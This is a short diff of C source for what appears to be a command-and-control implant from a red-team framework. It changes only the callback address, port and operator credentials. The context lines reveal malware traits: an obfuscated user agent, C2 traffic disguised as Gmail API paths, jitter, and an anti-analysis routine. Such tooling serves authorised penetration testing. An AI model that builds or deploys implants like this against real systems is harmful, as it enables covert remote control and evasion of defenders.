@@ -243,7 +243,7 @@ unsigned char OBF_USER_AGENT[] = { 126,92,73,90,95,95,82,28,6,29,3,19,27,100,90,
 #define DEBUG
 #define TIMEOUT 15
 #define MAX_RESPONSE_SIZE 2097152
-#define C2_URL "https://192.168.56.1:4444"
+#define C2_URL "https://192.168.122.1:4444"
 #define MALEABLE "/gmail/v1/users/"
 #define CLIENT_ID "lazyown_auto"
 #define LCLIENT_ID L"lazyown_auto"
@@ -251,10 +251,10 @@ unsigned char OBF_USER_AGENT[] = { 126,92,73,90,95,95,82,28,6,29,3,19,27,100,90,
 #define MIN_JITTER 30    // 30%
 #define MAX_JITTER 60    // 60%
 #define MAX_RETRIES 3
-#define C2_HOST "192.168.56.1"
-#define LC2_HOST L"192.168.56.1"
-#define C2_USER "operator_jt4x06c4"
-#define C2_PASS "!q^loynNedDb)+_E2DyT"
+#define C2_HOST "192.168.122.1"
+#define LC2_HOST L"192.168.122.1"
+#define C2_USER "operator_o9q7h8pw"
+#define C2_PASS "q)Y#_Ge&fxRJoPnCo%^e"
 #define C2_PORT 4444
 #define CONFIG_PATH L"/config.json"
 #define C2_PATH "/gmail/v1/users/lazyown_auto"
@@ -1583,7 +1583,7 @@ BOOL anti_analysis() {
 }
 
 BOOL load_lazyconf() {
-    const char* url = "https://192.168.56.1:4444/config.json";
+    const char* url = "https://192.168.122.1:4444/config.json";
     const char* method = "GET";
     const char* data = NULL;
     int max_retries = 3;
